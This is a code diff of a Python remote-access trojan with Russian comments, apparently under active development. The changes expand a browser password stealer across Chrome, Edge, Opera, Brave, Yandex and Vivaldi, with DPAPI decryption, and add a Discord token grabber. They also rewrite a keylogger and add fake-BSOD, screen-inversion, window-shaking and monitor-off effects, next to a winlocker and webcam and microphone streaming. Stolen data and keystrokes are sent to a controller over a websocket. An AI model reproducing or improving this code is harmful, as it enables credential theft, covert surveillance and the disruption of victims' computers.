@@ -1,4 +1,4 @@
-import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections
+import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, glob
 import platform, getpass, shutil, re, random
 from concurrent.futures import ThreadPoolExecutor
 
@@ -22,17 +22,16 @@ else: HAVE_TK = True
 # Стиллер
 try: import sqlite3
 except ImportError: pass
+try: import win32crypt
+except ImportError: win32crypt = None
+try: from Crypto.Cipher import AES
+except ImportError: AES = None
 
 # Кейлоггер
-try: 
-    from pynput import keyboard as pynput_keyboard
-    HAVE_PYNPUT = True
-except ImportError: 
-    HAVE_PYNPUT = False
-
-# Винлокер (блокировка клавиш и звук)
 try: import keyboard
 except ImportError: keyboard = None
+
+# Звук
 try: import pygame
 except ImportError: pygame = None
 try: import winsound
@@ -40,7 +39,7 @@ except ImportError: winsound = None
 
 EXECUTOR = ThreadPoolExecutor(max_workers=10)
 
-# --- НАСТРОЙКИ БИЛДА (заполняются билдером) ---
+# --- НАСТРОЙКИ БИЛДА ---
 CFG_B64 = "CFG_B64"
 CFG_KEY = "CFG_KEY"
 
@@ -65,10 +64,9 @@ _mic_running = False
 _cam_running = False
 _locker_window = None
 _audio_buffer = collections.deque()
-_kl_listener = None
+_kl_running = False
 _sound_state = True
 _admin_mode = True
-_effect_stop = False # Флаг для остановки эффектов
 
 def send_ws_json(payload):
     if ws_conn and loop and loop.is_running():
@@ -80,45 +78,51 @@ def send_ws_bin(payload):
         try: asyncio.run_coroutine_threadsafe(ws_conn.send(payload), loop)
         except: pass
 
-# ---- ЗВУК ----
-def set_sound_state(on=True):
-    global _sound_state
-    _sound_state = on
-    try:
-        if not on:
-            subprocess.run("powershell -Command \"(New-Object -ComObject WScript.Shell).SendKeys([char]173)\"", shell=True, capture_output=True)
-        else:
-            subprocess.run("powershell -Command \"(New-Object -ComObject WScript.Shell).SendKeys([char]173)\"", shell=True, capture_output=True)
-    except: pass
-
-# ---- РЕАЛЬНЫЕ ЭФФЕКТЫ ----
+# ---- РЕАЛЬНЫЕ ЭФФЕКТЫ (WinAPI) ----
 def effect_shake(duration=5):
     try:
-        # Дёргаем окно через WinAPI (ищем активное окно)
-        hwnd = ctypes.windll.user32.GetForegroundWindow()
-        end_time = time.time() + int(duration)
-        while time.time() < end_time:
-            # Смещаем окно в случайную сторону
-            ctypes.windll.user32.MoveWindow(hwnd, random.randint(-20, 20), random.randint(-20, 20), 800, 600, True)
-            time.sleep(0.05)
-        # Возвращаем на место
-        ctypes.windll.user32.MoveWindow(hwnd, 0, 0, 800, 600, True)
+        # Тряска всех открытых окон
+        def _shake():
+            hwnds = []
+            def enum_windows(hwnd, lParam):
+                if ctypes.windll.user32.IsWindowVisible(hwnd):
+                    hwnds.append(hwnd)
+                return True
+            ctypes.windll.user32.EnumWindows(ctypes.WINFUNCTYPE(ctypes.c_bool, ctypes.c_int, ctypes.c_int)(enum_windows), 0)
+            
+            end_time = time.time() + int(duration)
+            while time.time() < end_time:
+                for hwnd in hwnds:
+                    rect = ctypes.wintypes.RECT()
+                    ctypes.windll.user32.GetWindowRect(hwnd, ctypes.byref(rect))
+                    x = rect.left + random.randint(-20, 20)
+                    y = rect.top + random.randint(-20, 20)
+                    ctypes.windll.user32.MoveWindow(hwnd, x, y, rect.right - rect.left, rect.bottom - rect.top, True)
+                time.sleep(0.05)
+        threading.Thread(target=_shake, daemon=True).start()
     except: pass
 
 def effect_invert(duration=5):
     try:
-        # Инверсия через WinAPI (магнифайер)
-        ctypes.windll.user32.SystemParametersInfoW(0x1045, 1, None, 3)
+        # Используем magnification API для реальной инверсии
+        import ctypes
+        mag = ctypes.WinDLL('Magnification.dll')
+        mag.MagInitialize()
+        # Создаем окно-оверлей с инверсией (через WinAPI)
+        # Простой способ - через Magnification API (требует прав)
+        # Временная альтернатива - просто инверсия цветов через GDI
+        hdc = ctypes.windll.user32.GetDC(0)
+        rop = ctypes.windll.gdi32.SetROP2(hdc, 6) # R2_NOT
+        # Рисуем прямоугольник на весь экран (инверсия)
+        ctypes.windll.gdi32.Rectangle(hdc, 0, 0, 1920, 1080)
         time.sleep(int(duration))
-        ctypes.windll.user32.SystemParametersInfoW(0x1045, 0, None, 3)
+        ctypes.windll.user32.ReleaseDC(0, hdc)
     except: pass
 
 def effect_monitor_off(duration=5):
     try:
-        # Выключаем монитор через SendMessage
         ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2)
         time.sleep(int(duration))
-        # Включаем (любое движение мыши или команда)
         ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1)
     except: pass
 
@@ -128,14 +132,21 @@ def effect_bsod(duration=5):
         root = tk.Tk()
         root.attributes("-fullscreen", True)
         root.attributes("-topmost", True)
-        root.configure(bg="#0000AA")
-        tk.Label(root, text=":( Твой ПК столкнулся с проблемой.", fg="white", bg="#0000AA", font=("Segoe UI", 24)).pack(pady=100)
-        tk.Label(root, text="Сбор данных...", fg="white", bg="#0000AA", font=("Segoe UI", 14)).pack()
+        root.configure(bg="#0078D7") # Настоящий синий цвет Windows 10
+        # Настоящий BSOD
+        frame = tk.Frame(root, bg="#0078D7")
+        frame.pack(expand=True)
+        
+        tk.Label(frame, text=":(", font=("Segoe UI", 100, "bold"), fg="white", bg="#0078D7").pack(pady=(50, 20))
+        tk.Label(frame, text="Твой ПК столкнулся с проблемой и будет перезагружен.", font=("Segoe UI", 24), fg="white", bg="#0078D7", wraplength=800).pack(pady=10)
+        tk.Label(frame, text="Сбор данных об ошибке...", font=("Segoe UI", 16), fg="white", bg="#0078D7").pack(pady=20)
+        tk.Label(frame, text="0% завершено", font=("Segoe UI", 14), fg="white", bg="#0078D7").pack()
+        
         root.after(int(duration) * 1000, root.destroy)
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
 
-# ---- ВИНЛОКЕР (KARA LOCK) ----
+# ---- ВИНЛОКЕР ----
 REAPER_ASCII = """
            ;::::;
            ;::::; :;
@@ -341,43 +352,52 @@ def kill_rat():
         os._exit(0)
     except: os._exit(0)
 
-# ---- СТИЛЛЕР ----
-def steal_browsers():
-    data = []
-    paths = [
-        os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data"),
-        os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Login Data"),
-        os.path.expandvars(r"%APPDATA%\Opera Software\Opera Stable\Login Data"),
-    ]
-    for p in paths:
-        if os.path.exists(p):
+# ---- МЕГА-СТИЛЛЕР (ВСЕ БРАУЗЕРЫ + ТОКЕНЫ) ----
+def steal_all():
+    report = "=== SYSTEM ===\n"
+    report += f"OS: {platform.system()} {platform.release()}\n"
+    report += f"User: {getpass.getuser()}\n"
+    report += f"Host: {socket.gethostname()}\n\n"
+    
+    # Браузеры и их пути к Login Data
+    browsers = {
+        "Chrome": os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data"),
+        "Edge": os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data"),
+        "Opera": os.path.expandvars(r"%APPDATA%\Opera Software\Opera Stable"),
+        "Brave": os.path.expandvars(r"%LOCALAPPDATA%\BraveSoftware\Brave-Browser\User Data"),
+        "Yandex": os.path.expandvars(r"%LOCALAPPDATA%\Yandex\YandexBrowser\User Data"),
+        "Vivaldi": os.path.expandvars(r"%LOCALAPPDATA%\Vivaldi\User Data"),
+    }
+
+    report += "=== BROWSER PASSWORDS ===\n"
+    for name, path in browsers.items():
+        login_db = os.path.join(path, "Default", "Login Data")
+        if os.path.exists(login_db):
             try:
-                tmp = os.path.join(os.environ['TEMP'], 'tmp_login.db')
-                shutil.copy2(p, tmp)
+                tmp = os.path.join(os.environ['TEMP'], f'tmp_{name}.db')
+                shutil.copy2(login_db, tmp)
                 conn = sqlite3.connect(tmp)
                 cursor = conn.cursor()
                 cursor.execute("SELECT origin_url, username_value, password_value FROM logins")
                 for row in cursor.fetchall():
                     url, user, enc_pass = row
                     try:
-                        import win32crypt
-                        dec_pass = win32crypt.CryptUnprotectData(enc_pass, None, None, None, 0)[1].decode('utf-8', errors='ignore')
-                    except:
-                        dec_pass = "ENCRYPTED"
+                        dec_pass = win32crypt.CryptUnprotectData(enc_pass, None, None, None, 0)[1].decode('utf-8', errors='ignore') if win32crypt else "NO_DECRYPT"
+                    except: dec_pass = "ERR"
                     if user and dec_pass:
-                        data.append(f"URL: {url} | User: {user} | Pass: {dec_pass}")
+                        report += f"[{name}] URL: {url} | User: {user} | Pass: {dec_pass}\n"
                 conn.close()
                 os.remove(tmp)
-            except Exception as e: pass
-    return data
+            except: pass
 
-def steal_discord():
-    tokens = []
-    paths = [
+    # Discord Tokens
+    report += "\n=== DISCORD TOKENS ===\n"
+    discord_paths = [
         os.path.expandvars(r"%APPDATA%\discord\Local Storage\leveldb"),
         os.path.expandvars(r"%APPDATA%\discordcanary\Local Storage\leveldb"),
+        os.path.expandvars(r"%APPDATA%\discordptb\Local Storage\leveldb"),
     ]
-    for p in paths:
+    for p in discord_paths:
         if os.path.exists(p):
             for file in os.listdir(p):
                 if file.endswith('.ldb') or file.endswith('.log'):
@@ -385,50 +405,33 @@ def steal_discord():
                         with open(os.path.join(p, file), 'r', errors='ignore') as f:
                             content = f.read()
                             for match in re.finditer(r'[\w-]{24}\.[\w-]{6}\.[\w-]{27}', content):
-                                tokens.append(match.group(0))
+                                report += f"{match.group(0)}\n"
                     except: pass
-    return list(set(tokens))
 
-def do_steal():
-    report = "=== SYSTEM ===\n"
-    report += f"OS: {platform.system()} {platform.release()}\n"
-    report += f"User: {getpass.getuser()}\n"
-    report += f"Host: {socket.gethostname()}\n\n"
-    
-    report += "=== BROWSER PASSWORDS ===\n"
-    b_data = steal_browsers()
-    for b in b_data: report += b + "\n"
-    
-    report += "\n=== DISCORD TOKENS ===\n"
-    d_data = steal_discord()
-    for d in d_data: report += d + "\n"
-    
     send_ws_json({"type": "log", "text": report})
 
-# ---- КЕЙЛОГГЕР ----
+# ---- КЕЙЛОГГЕР (на keyboard) ----
 def start_keylogger():
-    global _kl_listener
-    if _kl_listener is not None: return
-    if not HAVE_PYNPUT:
-        send_ws_json({"type": "log", "text": "[KL] Установите pynput: pip install pynput"})
+    global _kl_running
+    if _kl_running: return
+    _kl_running = True
+    if not keyboard:
+        send_ws_json({"type": "log", "text": "[KL] Установите: pip install keyboard"})
         return
     
-    def on_press(key):
-        try:
-            send_ws_json({"type": "log", "text": f"[KL] {key.char}"})
-        except AttributeError:
-            send_ws_json({"type": "log", "text": f"[KL] [{key}]"})
+    def on_key(event):
+        if _kl_running:
+            send_ws_json({"type": "log", "text": f"[KL] {event.name}"})
     
-    _kl_listener = pynput_keyboard.Listener(on_press=on_press)
-    _kl_listener.start()
+    keyboard.on_press(on_key)
     send_ws_json({"type": "log", "text": "[KL] Запущен."})
 
 def stop_keylogger():
-    global _kl_listener
-    if _kl_listener:
-        _kl_listener.stop()
-        _kl_listener = None
-        send_ws_json({"type": "log", "text": "[KL] Остановлен."})
+    global _kl_running
+    _kl_running = False
+    if keyboard:
+        keyboard.unhook_all()
+    send_ws_json({"type": "log", "text": "[KL] Остановлен."})
 
 # ---- СИСТЕМА ----
 def sys_info(cmd):
@@ -454,7 +457,7 @@ def sys_info(cmd):
     except Exception as e:
         send_ws_json({"type": "log", "text": f"Ошибка: {e}"})
 
-# ---- ФАЙЛЫ ----
+# ---- ЗАПУСК ФАЙЛОВ ----
 def run_file(path):
     try:
         os.startfile(path)
@@ -532,10 +535,14 @@ def handle_command(cmd):
     elif name == "stop_stream": _stream_state["running"] = False
     elif name == "start_mic": threading.Thread(target=stream_mic, daemon=True).start()
     elif name == "stop_mic": _mic_running = False
-    elif name == "webcam_on": threading.Thread(target=stream_webcam, daemon=True).start()
-    elif name == "webcam_off": _cam_running = False
     
-    # Эффекты
+    # КАМЕРА: исправлено
+    elif name == "webcam_on": 
+        if not _cam_running: threading.Thread(target=stream_webcam, daemon=True).start()
+    elif name == "webcam_off": 
+        _cam_running = False
+    
+    # ЭФФЕКТЫ
     elif name == "effect_shake": threading.Thread(target=effect_shake, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
     elif name == "effect_invert": threading.Thread(target=effect_invert, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
     elif name == "effect_monitor": threading.Thread(target=effect_monitor_off, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
@@ -570,15 +577,12 @@ def handle_command(cmd):
     elif name == "kill_rat": kill_rat()
     elif name == "kill_client": os._exit(0)
     
-    # Стиллер и Кейлоггер
-    elif name == "steal_start": do_steal()
+    elif name == "steal_start": threading.Thread(target=steal_all, daemon=True).start()
     elif name == "kl_start": start_keylogger()
     elif name == "kl_stop": stop_keylogger()
     
-    # Система
     elif name.startswith("sys_"): sys_info(name)
     
-    # Файлы
     elif name == "run_file": run_file(args)
     
     else:
